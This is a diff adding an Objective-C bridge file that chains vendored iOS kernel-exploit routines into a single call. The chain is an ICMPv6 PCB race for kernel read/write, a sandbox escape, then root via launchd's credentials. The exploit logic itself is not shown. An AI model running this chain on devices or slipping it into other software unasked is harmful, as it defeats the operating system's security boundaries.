@@ -1,0 +1,86 @@
+//
+//  DarkswordBridge.m
+//  FileMaster
+//
+//  集成层：把 lara 的 kexploit 流程串成一次调用。
+//  exploit 逻辑全部来自 vendor 的 larakit/（darksword.m / offsets.m / utils.m / sbx.m），
+//  本文件只做编排与日志转发，不包含漏洞利用技术本身。
+//
+
+#import "DarkswordBridge.h"
+#import "darksword.h"
+#import "offsets.h"
+#import "utils.h"
+#import "sbx.h"
+
+static DarkswordLogBlock gLogBlock = nil;
+static DarkswordProgressBlock gProgressBlock = nil;
+
+static void bridge_log_trampoline(const char *message) {
+    DarkswordLogBlock block = gLogBlock;
+    if (block && message) {
+        block([NSString stringWithUTF8String:message]);
+    }
+}
+
+static void bridge_progress_trampoline(double progress) {
+    DarkswordProgressBlock block = gProgressBlock;
+    if (block) {
+        block(progress);
+    }
+}
+
+@implementation DarkswordBridge
+
++ (void)setLogBlock:(DarkswordLogBlock)block {
+    gLogBlock = block;
+    ds_set_log_callback(block ? bridge_log_trampoline : NULL);
+    sbx_setlogcallback(block ? bridge_log_trampoline : NULL);
+}
+
++ (void)setProgressBlock:(DarkswordProgressBlock)block {
+    gProgressBlock = block;
+    ds_set_progress_callback(block ? bridge_progress_trampoline : NULL);
+}
+
++ (NSInteger)attempt {
+    if (getuid() == 0) {
+        return 10;
+    }
+
+    // 1) 基础偏移（inpcb / socket / protosw，按版本硬编码；
+    //    版本门槛 16.0-26.0.x 已由 Swift 层保证，否则上游会直接 exit）
+    init_offsets();
+    offsets_init();
+
+    // 2) 内核缓存：无缓存则联网下载当前设备的，再用 XPF 解析出
+    //    kernproc / allproc / proc_ro / ucred 等偏移并缓存到 UserDefaults
+    if (!dlkcache()) {
+        return -1;
+    }
+
+    // 3) DarkSword 内核利用：ICMPv6 PCB 竞态 → 内核读写原语 + self proc
+    int r = ds_run();
+    if (r != 0 || !ds_is_ready()) {
+        return -2;
+    }
+
+    uint64_t selfProc = ds_get_our_proc();
+    if (selfProc == 0) {
+        return -3;
+    }
+
+    // 4) 解除本进程沙盒（带验证），5) 换用 launchd 的 ucred 提权为 root（自验 getuid）
+    int s = sbx_escape(selfProc);
+    int e = sbx_elevate();
+
+    if (e == 0 && getuid() == 0) {
+        return 0;
+    }
+    if (s == 0) {
+        return 2;
+    }
+    return 3;
+}
+
+@end
